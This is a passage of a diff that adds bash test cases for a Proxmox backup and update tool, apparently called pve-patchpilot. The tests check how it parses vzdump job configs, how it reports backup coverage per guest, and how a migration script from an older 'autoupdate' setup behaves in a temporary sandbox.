+eq "drill backups: own vs pve-patchpilot's update backups, newest first, bad storage skipped" "102 own $((N0 - 86400))|102 own $((N0 - 11 * 86400))|104 update $((N0 - 86400))" "$(awk -F'\t' '{print $1, $6, $3}' "$DW/b" | paste -sd'|')"
+cat >"$DW/jobs.cfg" <<'JOBS'
+vzdump: backup-all
+	schedule 02:00
+	all 1
+	exclude 105,106
+	storage nas
+	enabled 1
+
+vzdump: backup-some
+	schedule sun 03:00
+	vmid 107, 108
+	storage local
+
+vzdump: backup-off
+	schedule daily
+	vmid 109
+	enabled 0
+
+vzdump: backup-pool
+	schedule mon
+	pool media
+	storage nas
+
+realm-sync: other
+	schedule daily
+JOBS
+printf 'media\t110,111\n' >"$DW/pools"
+eq "drill jobs: all+exclude, vmid list, disabled skipped, pool members" \
+   "backup-all|02:00|nas|100,102,104 backup-some|sun 03:00|local|107,108 backup-pool|mon|nas|110,111" \
+   "$($DP jobs "$DW/jobs.cfg" 100,102,104,105,106 "$DW/pools" | tr '\t' '|' | paste -sd' ')"
+$DP jobs "$DW/jobs.cfg" 100,102,104,105,106 "$DW/pools" >"$DW/j"
+printf '100\tCT\tsolo\t3221225472\tlocal-lvm\n102\tCT\timmich\t0\tlocal-lvm\n104\tCT\told\t0\tlocal-lvm\n105\tCT\tkuma\t0\tlocal-lvm\n' >"$DW/g"
+printf '105\tlocal:backup/x\t%s\t10\tlocal\town\n' $((N0 - 20 * 86400)) >>"$DW/b"
+COV=$($DP coverage "$DW/g" "$DW/b" "$DW/j" "$N0" 8)
+eq "coverage: job, recent backup -> ok" "ok" "$(awk -F'\t' '$1==102 {print $2}' <<<"$COV")"
+eq "coverage: job covers it but no backup yet -> none" "none" "$(awk -F'\t' '$1==100 {print $2}' <<<"$COV")"
+eq "coverage: only update backups don't count" "1" "$(awk -F'\t' '$1==104 && $2=="none"' <<<"$COV" | grep -c 'update backup(s), removed by retention')"
+eq "coverage: backup made by hand, no job -> nojob" "nojob" "$(awk -F'\t' '$1==105 {print $2}' <<<"$COV")"
+printf '100\tCT\tsolo\t3221225472\tlocal-lvm\n' >"$DW/g2"; : >"$DW/j2"
+eq "coverage: no job, no backup -> says where the only copy is" "CT100 solo: no backup and no backup job (its data, 3.0 GiB used, exists only on local-lvm)" "$($DP coverage "$DW/g2" /dev/null "$DW/j2" "$N0" 8 | cut -f3)"
+printf '102\tlocal:backup/old\t%s\t10\tlocal\town\n' $((N0 - 10 * 86400)) >"$DW/b3"
+eq "coverage: job but newest backup too old -> old" "old" "$($DP coverage "$DW/g" "$DW/b3" "$DW/j" "$N0" 8 | awk -F'\t' '$1==102 {print $2}')"
+rm -rf "$DW"
+
+echo "== migrate-from-autoupdate.sh (in a ROOT= sandbox)"
+MR=$(mktemp -d); mkdir -p "$MR/etc/autoupdate/guests.d" "$MR/var/lib/autoupdate/guests" "$MR/etc/pve-patchpilot/guests.d"
+printf 'NTFY_URL="http://192.0.2.1/t"\n' >"$MR/etc/autoupdate/autoupdate.conf"; printf 'OS_UPDATE=1\n' >"$MR/etc/autoupdate/guests.d/100.conf"
+echo '{}' >"$MR/var/lib/autoupdate/last-run-guests.json"; chmod 755 "$MR/var/lib/autoupdate"
+eq "migrate: dry run changes nothing" "0|no" "$(ROOT=$MR "$HERE/../tools/migrate-from-autoupdate.sh" >/dev/null 2>&1; echo $?)|$([ -e "$MR/etc/pve-patchpilot/pve-patchpilot.conf" ] && echo yes || echo no)"
+eq "migrate: config + old names pinned, guests.d and state copied, state dir stays 0700, no systemctl" "0|3|yes|yes|700|600" \
+   "$(ROOT=$MR "$HERE/../tools/migrate-from-autoupdate.sh" --apply >/dev/null 2>&1; echo $?)|$(grep -cE '^(SNAP_PREFIX|TAG_PREFIX|VZDUMP_NOTES_PREFIX)=' "$MR/etc/pve-patchpilot/pve-patchpilot.conf")|$([ -e "$MR/etc/pve-patchpilot/guests.d/100.conf" ] && echo yes)|$([ -e "$MR/var/lib/pve-patchpilot/last-run-guests.json" ] && echo yes)|$(stat -c %a "$MR/var/lib/pve-patchpilot")|$(stat -c %a "$MR/etc/pve-patchpilot/pve-patchpilot.conf")"
+rm -rf "$MR"
+
+echo; echo "passed=$pass failed=$fail"
+[ "$fail" -eq 0 ]
